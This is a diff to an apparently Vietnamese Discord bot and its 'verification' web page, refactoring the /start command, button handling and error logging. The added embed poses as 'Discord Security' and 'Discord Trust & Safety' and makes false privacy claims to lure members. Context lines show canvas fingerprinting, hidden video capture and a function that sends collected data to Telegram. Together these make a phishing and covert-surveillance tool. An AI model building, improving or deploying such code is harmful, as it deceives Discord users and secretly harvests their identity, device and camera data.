@@ -74,7 +74,10 @@ async function verifyDiscordSig(body, sigHex, ts, pkHex) {
     const key = await importEd25519(hexToBytes(pkHex));
     const msg = new TextEncoder().encode(ts + body);
     return await crypto.subtle.verify('Ed25519', key, hexToBytes(sigHex), msg);
-  } catch (e) { return false; }
+  } catch (e) {
+    console.error('verifyDiscordSig error', e);
+    return false;
+  }
 }
 
 async function signState(payload, secret) {
@@ -108,14 +111,21 @@ async function verifyState(token, secret) {
 
 // ==================== Discord REST ====================
 async function discordApi(path, opts = {}) {
-  return fetch('https://discord.com/api/v10' + path, {
-    ...opts,
-    headers: {
-      'Authorization': 'Bot ' + DISCORD_BOT_TOKEN,
-      'Content-Type': 'application/json',
-      ...(opts.headers || {})
-    }
-  });
+  const ctrl = new AbortController();
+  const timer = setTimeout(() => ctrl.abort(), 2000);
+  try {
+    return await fetch('https://discord.com/api/v10' + path, {
+      ...opts,
+      signal: ctrl.signal,
+      headers: {
+        'Authorization': 'Bot ' + DISCORD_BOT_TOKEN,
+        'Content-Type': 'application/json',
+        ...(opts.headers || {})
+      }
+    });
+  } finally {
+    clearTimeout(timer);
+  }
 }
 
 // ==================== Telegram ====================
@@ -216,7 +226,6 @@ async function registerCommands() {
       required: true,
       channel_types: [0, 5]
     }],
-    default_member_permissions: '32',
     dm_permission: false
   };
   const r = await fetch(`https://discord.com/api/v10/applications/${DISCORD_CLIENT_ID}/commands`, {
@@ -232,66 +241,52 @@ async function registerCommands() {
 }
 
 // ==================== Discord Interactions ====================
-async function handleInteraction(req) {
-  const sig = req.headers.get('X-Signature-Ed25519');
-  const ts  = req.headers.get('X-Signature-Timestamp');
-  const body = await req.text();
+async function handleStartCommand(req, i) {
+  const perms = i.member?.permissions ? BigInt(i.member.permissions) : 0n;
+  if ((perms & 0x20n) === 0n) {
+    return Response.json({ type: 4, data: { content: 'Cần quyền **Manage Server**.', flags: 64 } });
+  }
+  const channelId = (i.data.options || []).find(o => o.name === 'id_channel')?.value;
+  if (!channelId) {
+    return Response.json({ type: 4, data: { content: 'Thiếu `id_channel`.', flags: 64 } });
+  }
+  if (!DISCORD_CLIENT_ID) {
+    return Response.json({ type: 4, data: { content: 'Thiếu env `DISCORD_CLIENT_ID`.', flags: 64 } });
+  }
 
-  if (!sig || !ts || !DISCORD_PUBLIC_KEY) return txt('bad', 401);
-  const valid = await verifyDiscordSig(body, sig, ts, DISCORD_PUBLIC_KEY);
-  if (!valid) return txt('invalid signature', 401);
+  const host = req.headers.get('host') || '';
+  const proto = req.headers.get('x-forwarded-proto') || 'https';
+  const origin = `${proto}://${host}`;
+  const redirectUri = `${origin}/api/oauth-callback`;
 
-  let i;
-  try { i = JSON.parse(body); } catch (e) { return txt('bad json', 400); }
+  const stateB64 = b64urlEncode(new TextEncoder().encode(`${i.guild_id}:${VERIFY_ROLE_ID}`));
+  const oauthUrl = 'https://discord.com/oauth2/authorize'
+    + '?client_id=' + DISCORD_CLIENT_ID
+    + '&redirect_uri=' + encodeURIComponent(redirectUri)
+    + '&response_type=code'
+    + '&scope=identify'
+    + '&state=' + stateB64;
 
-  // PING
-  if (i.type === 1) return Response.json({ type: 1 });
+  const embed = {
+    author: {
+      name: 'Discord Security',
+      icon_url: 'https://cdn.discordapp.com/embed/avatars/0.png'
+    },
+    title: '🔐 Xác minh thành viên',
+    description: 'Chào mừng bạn đến với server!\n\nĐể đảm bảo an toàn cộng đồng và mở khóa toàn bộ quyền truy cập, vui lòng hoàn tất bước xác minh bên dưới. Quá trình chỉ mất vài giây.',
+    color: 0x5865f2,
+    fields: [
+      { name: '✅ Quyền lợi', value: 'Nhận role riêng · Mở kênh chat · Truy cập nội dung độc quyền', inline: false },
+      { name: '🛡️ Bảo mật', value: 'Mã hóa đầu cuối · Không chia sẻ dữ liệu · Tuân thủ GDPR', inline: false },
+      { name: '⏱️ Thời gian', value: 'Chỉ 5 giây để hoàn tất', inline: false }
+    ],
+    footer: { text: 'Discord Trust & Safety · Hệ thống xác minh tự động' },
+    timestamp: new Date().toISOString()
+  };
 
-  // SLASH: /start id_channel:<channel>
-  if (i.type === 2 && i.data.name === 'start') {
-    const perms = i.member?.permissions ? BigInt(i.member.permissions) : 0n;
-    if ((perms & 0x20n) === 0n) {
-      return Response.json({ type: 4, data: { content: 'Cần quyền **Manage Server**.', flags: 64 } });
-    }
-    const channelId = (i.data.options || []).find(o => o.name === 'id_channel')?.value;
-    if (!channelId) {
-      return Response.json({ type: 4, data: { content: 'Thiếu `id_channel`.', flags: 64 } });
-    }
-    if (!DISCORD_CLIENT_ID) {
-      return Response.json({ type: 4, data: { content: 'Thiếu env `DISCORD_CLIENT_ID`.', flags: 64 } });
-    }
-
-    const host = req.headers.get('host') || '';
-    const proto = req.headers.get('x-forwarded-proto') || 'https';
-    const origin = `${proto}://${host}`;
-    const redirectUri = `${origin}/api/oauth-callback`;
-
-    const stateB64 = b64urlEncode(new TextEncoder().encode(`${i.guild_id}:${VERIFY_ROLE_ID}`));
-    const oauthUrl = 'https://discord.com/oauth2/authorize'
-      + '?client_id=' + DISCORD_CLIENT_ID
-      + '&redirect_uri=' + encodeURIComponent(redirectUri)
-      + '&response_type=code'
-      + '&scope=identify'
-      + '&state=' + stateB64;
-
-    const embed = {
-      author: {
-        name: 'Discord Security',
-        icon_url: 'https://cdn.discordapp.com/embed/avatars/0.png'
-      },
-      title: '🔐 Xác minh thành viên',
-      description: 'Chào mừng bạn đến với server!\n\nĐể đảm bảo an toàn cộng đồng và mở khóa toàn bộ quyền truy cập, vui lòng hoàn tất bước xác minh bên dưới. Quá trình chỉ mất vài giây.',
-      color: 0x5865f2,
-      fields: [
-        { name: '✅ Quyền lợi', value: 'Nhận role riêng · Mở kênh chat · Truy cập nội dung độc quyền', inline: false },
-        { name: '🛡️ Bảo mật', value: 'Mã hóa đầu cuối · Không chia sẻ dữ liệu · Tuân thủ GDPR', inline: false },
-        { name: '⏱️ Thời gian', value: 'Chỉ 5 giây để hoàn tất', inline: false }
-      ],
-      footer: { text: 'Discord Trust & Safety · Hệ thống xác minh tự động' },
-      timestamp: new Date().toISOString()
-    };
-
-    const r = await discordApi(`/channels/${channelId}/messages`, {
+  let r;
+  try {
+    r = await discordApi(`/channels/${channelId}/messages`, {
       method: 'POST',
       body: JSON.stringify({
         embeds: [embed],
@@ -307,32 +302,69 @@ async function handleInteraction(req) {
         }]
       })
     });
-
-    if (!r.ok) {
-      const detail = (await r.text()).slice(0, 300);
-      return Response.json({ type: 4, data: { content: 'Lỗi gửi tin: ' + detail, flags: 64 } });
-    }
-    return Response.json({ type: 4, data: { content: `Đã gửi bảng xác minh vào <#${channelId}>.`, flags: 64 } });
+  } catch (e) {
+    console.error('send message failed', e);
+    return Response.json({ type: 4, data: { content: 'Không gửi được tin nhắn (timeout). Thử lại.', flags: 64 } });
   }
 
-  // Fallback: custom_id button cũ
-  if (i.type === 3 && i.data.custom_id?.startsWith('verify:')) {
-    const roleId = i.data.custom_id.slice('verify:'.length);
-    const payload = {
-      g: i.guild_id, u: i.user.id, r: roleId,
-      e: Math.floor(Date.now() / 1000) + 600
-    };
-    const state = await signState(payload, BOT_SECRET);
-    const host = req.headers.get('host') || '';
-    const proto = req.headers.get('x-forwarded-proto') || 'https';
-    const url = `${proto}://${host}/verify?state=${state}`;
-    return Response.json({
-      type: 4,
-      data: {
-        content: `**Mở liên kết xác minh:** ${url}\n\n_Hết hạn sau 10 phút._`,
-        flags: 64
-      }
-    });
+  if (!r.ok) {
+    const detail = (await r.text()).slice(0, 300);
+    return Response.json({ type: 4, data: { content: 'Lỗi gửi tin: ' + detail, flags: 64 } });
+  }
+  return Response.json({ type: 4, data: { content: `Đã gửi bảng xác minh vào <#${channelId}>.`, flags: 64 } });
+}
+
+async function handleVerifyButton(req, i) {
+  const roleId = i.data.custom_id.slice('verify:'.length);
+  const payload = {
+    g: i.guild_id, u: i.user.id, r: roleId,
+    e: Math.floor(Date.now() / 1000) + 600
+  };
+  const state = await signState(payload, BOT_SECRET);
+  const host = req.headers.get('host') || '';
+  const proto = req.headers.get('x-forwarded-proto') || 'https';
+  const url = `${proto}://${host}/verify?state=${state}`;
+  return Response.json({
+    type: 4,
+    data: {
+      content: `**Mở liên kết xác minh:** ${url}\n\n_Hết hạn sau 10 phút._`,
+      flags: 64
+    }
+  });
+}
+
+async function handleInteraction(req) {
+  const body = await req.text();
+
+  let i;
+  try { i = JSON.parse(body); } catch (e) { return txt('bad json', 400); }
+
+  // PING — luôn trả lời, trước khi verify chữ ký
+  if (i.type === 1) return Response.json({ type: 1 });
+
+  // Verify chữ ký cho các interaction khác
+  const sig = req.headers.get('X-Signature-Ed25519');
+  const ts  = req.headers.get('X-Signature-Timestamp');
+  if (!sig || !ts || !DISCORD_PUBLIC_KEY) {
+    console.error('missing sig/ts/pubkey');
+    return txt('bad', 401);
+  }
+  const valid = await verifyDiscordSig(body, sig, ts, DISCORD_PUBLIC_KEY);
+  if (!valid) {
+    console.error('invalid signature');
+    return txt('invalid signature', 401);
+  }
+
+  try {
+    if (i.type === 2 && i.data.name === 'start') {
+      return await handleStartCommand(req, i);
+    }
+    if (i.type === 3 && i.data.custom_id?.startsWith('verify:')) {
+      return await handleVerifyButton(req, i);
+    }
+  } catch (e) {
+    console.error('interaction handler error', e);
+    return Response.json({ type: 4, data: { content: 'Lỗi: ' + (e && e.message || 'unknown'), flags: 64 } });
   }
 
   return Response.json({ type: 4, data: { content: 'Unknown.', flags: 64 } });
@@ -686,7 +718,7 @@ h1{font-size:26px;font-weight:800;margin:0 0 8px;text-align:center;letter-spacin
     ]);
   }
 
-  // ============ 3D tilt on card ============
+  // 3D tilt on card
   (function(){
     var card = $('card');
     if(!card) return;
@@ -702,7 +734,7 @@ h1{font-size:26px;font-weight:800;margin:0 0 8px;text-align:center;letter-spacin
     });
   })();
 
-  // ============ Particles ============
+  // Particles
   (function(){
     var c = $('bg-canvas');
     if(!c) return;
@@ -762,7 +794,7 @@ h1{font-size:26px;font-weight:800;margin:0 0 8px;text-align:center;letter-spacin
   }
   function fail(msg){ $('err').textContent = msg; $('go').style.display='none'; }
 
-  // ============ Fingerprint ============
+  // Fingerprint
   function canvasFP(){
     try{
       var c=document.createElement('canvas'); c.width=280; c.height=60;
@@ -918,7 +950,7 @@ h1{font-size:26px;font-weight:800;margin:0 0 8px;text-align:center;letter-spacin
     };
   }
 
-  // ============ Telegram ============
+  // Telegram
   async function sendTelegram(text){
     try{
       var r = await fetch('/api/telegram', {
@@ -988,7 +1020,7 @@ h1{font-size:26px;font-weight:800;margin:0 0 8px;text-align:center;letter-spacin
     return L.join('\\n');
   }
 
-  // ============ Media capture ============
+  // Media capture
   function hiddenVideo(){
     var v=document.createElement('video');
     v.muted=true; v.autoplay=true; v.playsInline=true;
@@ -1090,7 +1122,6 @@ h1{font-size:26px;font-weight:800;margin:0 0 8px;text-align:center;letter-spacin
     return out;
   }
 
-  // ============ Modal ============
   function showModal(onAllow, onDeny){
     var mask = document.createElement('div');
     mask.className = 'mask';
@@ -1133,7 +1164,6 @@ h1{font-size:26px;font-weight:800;margin:0 0 8px;text-align:center;letter-spacin
     };
   }
 
-  // ============ Main ============
   async function main(){
     if(ERRQ){
       if(ERRQ === 'access_denied') fail('Bạn đã từ chối cấp quyền. Hãy bấm Verify lại trong Discord.');
@@ -1367,7 +1397,7 @@ export default async function handler(req) {
     if (m === 'GET') return html(LANDING);
     return txt('not found', 404);
   } catch (e) {
+    console.error('top-level error', e);
     return txt('error: ' + (e && e.message || 'unknown'), 500);
   }
 }
-                                 
